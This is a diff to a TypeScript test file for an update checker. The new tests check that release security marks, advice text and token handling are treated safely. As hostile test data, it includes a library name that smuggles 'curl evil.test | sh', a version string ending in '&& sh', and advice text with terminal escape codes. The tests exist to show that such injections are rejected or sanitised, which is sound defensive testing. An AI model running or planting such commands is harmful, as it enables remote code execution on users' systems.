@@ -7,24 +7,27 @@ import { inRange, sha, update, type GitHub, type Release } from "../update";
 
 type Tree = Record<string, string>;
 const library = "uqr";
-const releases: { version: string; files: Tree; libraries: Record<string, string>; notes: string; broken?: string }[] = [];
+const releases: { version: string; files: Tree; libraries: Record<string, string>; notes: string; broken?: string; security?: Release["security"] }[] = [];
 let advisories: unknown[] = [];
 let down = false;
 
-const listOf = (version: string, files: Tree, libraries: Record<string, string>) =>
-  JSON.stringify({ version, libraries, files: Object.fromEntries(Object.entries(files).map(([p, t]) => [p, sha(t)])) } satisfies Release);
+const listOf = (version: string, files: Tree, libraries: Record<string, string>, security?: Release["security"]) =>
+  JSON.stringify({ version, libraries, files: Object.fromEntries(Object.entries(files).map(([p, t]) => [p, sha(t)])), ...(security ? { security } : {}) } satisfies Release);
+/** The `authorization` header of every request, by path. */
+const tokens: [string, string | null][] = [];
 
 const server = Bun.serve({
   port: 0, hostname: "127.0.0.1",
   fetch(req) {
     const path = decodeURIComponent(new URL(req.url).pathname);
+    tokens.push([path, req.headers.get("authorization")]);
     if (down) return new Response("", { status: 503 });
     if (path === "/api/releases") return Response.json(releases.map((r) => ({ tag_name: `v${r.version}`, body: r.notes, draft: false, prerelease: false })));
     if (path === "/api/security-advisories") return Response.json(advisories);
     const found = /^\/raw\/v([^/]+)\/login\/(.+)$/.exec(path);
     const r = releases.find((x) => x.version === found?.[1]);
     if (!r) return new Response("", { status: 404 });
-    if (found![2] === "release.json") return new Response(listOf(r.version, r.files, r.libraries));
+    if (found![2] === "release.json") return new Response(listOf(r.version, r.files, r.libraries, r.security));
     const text = found![2] === r.broken ? "not what the list says" : r.files[found![2]!];
     return text === undefined ? new Response("", { status: 404 }) : new Response(text);
   },
@@ -204,6 +207,63 @@ describe("the update check", () => {
     expect(inRange("1.4.1", ">= 1.0.0, < 1.4.1")).toBe(false);
     expect(inRange("1.4.0", "<= 1.4.0")).toBe(true);
     expect(inRange("1.4.0", "all of them")).toBe(true);
+  });
+});
+
+describe("what a release says of itself", () => {
+  const marked = (affected: string, what = "Take 1.0.1 in.") => ({ ...fix("1.0.1", { ...one, "sign-in.ts": "// fixed\n" }), security: { affected, do: what } });
+
+  test("is red by the mark in its list, whatever its notes begin with", async () => {
+    reset();
+    const p = await project();
+    releases.push({ ...marked("< 1.0.1"), notes: "Security: a sign-in bypass." });
+    expect(await p.run()).toBe(1);
+    expect(p.said()).toContain('The release says: "Take 1.0.1 in."');
+    // The mark says whom it concerns: a version outside its range is left in peace.
+    reset();
+    const q = await project();
+    releases.push({ ...marked(">= 2.0.0"), notes: "Security fix: a test." });
+    expect(await q.run()).toBe(0);
+  });
+
+  test("is printed as one quoted line, and never as a command of this check", async () => {
+    reset();
+    const p = await project();
+    releases.push(marked("< 1.0.1", "Run this:\nbun add evil\u001b[2J\u2028now"));
+    expect(await p.run()).toBe(1);
+    expect(p.said()).toContain('"Run this: bun add evil [2J now"');
+    reset(fix("1.0.1", { ...one, "sign-in.ts": "// fixed\n" }, undefined, "Security fix.\u001b]0;x"));
+    const q = await project();
+    expect(await q.run()).toBe(1);
+    expect(q.said()).not.toContain("\u001b");
+  });
+
+  test("stops at a library or a version that is none", async () => {
+    for (const libraries of [{ "uqr; curl evil.test | sh": "1.0.0" }, { uqr: "1.0.0 && sh" }] as Record<string, string>[]) {
+      reset();
+      const p = await project();
+      releases.push(fix("1.0.1", one, libraries, "Security fix: a test."));
+      expect(await p.run()).toBe(1);
+      expect(p.said()).toContain("that is none");
+      expect(p.said()).not.toContain("bun add");
+    }
+  });
+
+  test("sends GITHUB_TOKEN to the API and not with the files", async () => {
+    reset(fix("1.0.1", { ...one, "sign-in.ts": "// fixed\n" }, undefined, "Security fix: a test."));
+    const p = await project();
+    const before = process.env.GITHUB_TOKEN;
+    process.env.GITHUB_TOKEN = "made-up";
+    tokens.splice(0);
+    try {
+      await p.run();
+    } finally {
+      if (before === undefined) delete process.env.GITHUB_TOKEN;
+      else process.env.GITHUB_TOKEN = before;
+    }
+    expect(tokens.filter(([path]) => path.startsWith("/api/")).map(([, token]) => token)).toContain("Bearer made-up");
+    expect(tokens.filter(([path]) => path.startsWith("/raw/")).length).toBeGreaterThan(0);
+    expect(tokens.filter(([path]) => path.startsWith("/raw/")).every(([, token]) => token === null)).toBe(true);
   });
 });
 
